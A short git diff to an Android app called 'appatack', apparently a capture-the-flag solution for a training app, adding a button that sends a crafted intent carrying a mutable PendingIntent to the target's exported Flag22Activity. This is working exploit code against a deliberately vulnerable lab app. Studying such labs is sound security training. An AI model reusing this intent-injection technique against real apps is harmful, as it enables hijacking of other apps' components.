@@ -1,5 +1,6 @@
 package com.example.appatack;
 
+import android.app.PendingIntent;
 import android.content.ComponentName;
 import android.content.Intent;
 import android.os.Bundle;
@@ -68,6 +69,18 @@ public class MainActivity extends AppCompatActivity {
                     "io.hextree.attacksurface.activities.Flag12Activity"));
             intent.putExtra("LOGIN", true);
             startActivity(intent);
+        });
+
+        Button btnFlag22 = findViewById(R.id.btnFlag22);
+        btnFlag22.setOnClickListener(v -> {
+            Intent pendingTarget = new Intent(MainActivity.this, ImplicitIntentActivity.class);
+            PendingIntent pendingIntent = PendingIntent.getActivity(MainActivity.this, 0, pendingTarget, PendingIntent.FLAG_MUTABLE);
+            Intent atackIntent = new Intent();
+            atackIntent.setComponent(new ComponentName(
+                    "io.hextree.attacksurface",
+                    "io.hextree.attacksurface.activities.Flag22Activity"));
+            atackIntent.putExtra("PENDING", pendingIntent);
+            startActivity(atackIntent);
         });
 
 
